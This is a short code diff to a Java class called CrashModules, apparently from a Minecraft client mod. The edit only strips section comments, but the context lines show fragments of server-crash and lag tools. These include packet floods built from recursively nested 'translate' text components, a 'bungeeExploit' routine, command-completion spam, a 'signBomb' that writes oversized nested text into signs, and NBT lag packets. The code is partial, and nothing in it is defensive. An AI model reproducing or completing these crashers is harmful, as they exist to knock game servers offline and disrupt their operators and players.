@@ -42,7 +42,6 @@ public class CrashModules {
         @Override public Id<? extends CustomPayload> getId() { return new Id<>(id); }
     }
 
-    // ---------- CRASHERS ----------
     public static void vortex1(int packets, int power) {
         String t = "{\"translate\":\"%1$s\",\"with\":[{\"translate\":\"%1$s%1$s%1$s%1$s\",\"with\":"
                  + "[{\"translate\":\"%1$s%1$s%1$s%1$s\",\"with\":[{\"translate\":\"%1$s%1$s%1$s%1$s\","
@@ -307,7 +306,6 @@ public class CrashModules {
         for (int i = 0; i < packets; i++) PacketHelper.send(pkt);
     }
 
-    // ---------- EXPLOITS ----------
     public static void bungeeExploit(int power, String mode) {
         Random r = new Random();
         for (int i = 0; i < power; i++) {
@@ -355,7 +353,6 @@ public class CrashModules {
             PacketHelper.send(new RequestCommandCompletionsC2SPacket(0, payload));
     }
 
-    // ---------- PACKSPAM ----------
     public static void packSpam(int packetsPerTick, int intervalMs, long totalLoops) {
         ScheduledExecutorService ex = Executors.newSingleThreadScheduledExecutor();
         long[] i = {0};
@@ -383,7 +380,6 @@ public class CrashModules {
         for (int i = 0; i < power; i++) PacketHelper.send(pkt);
     }
 
-    // ---------- BAN ----------
     public static void signBomb(int blocks, int depth) {
         BlockPos base = mc.player.getBlockPos();
         String bomb = "{\"translate\":\"%1$s\",\"with\":[{\"translate\":\"%1$s\",\"with\":["
@@ -415,7 +411,6 @@ public class CrashModules {
             PacketHelper.send(new UpdateSignC2SPacket(pos, true, mega, mega, mega, mega));
     }
 
-    // ---------- SOFTLAG ----------
     public static void softNbtLag(int packets) {
         if (mc.player == null) return;
         NbtCompound root = new NbtCompound();
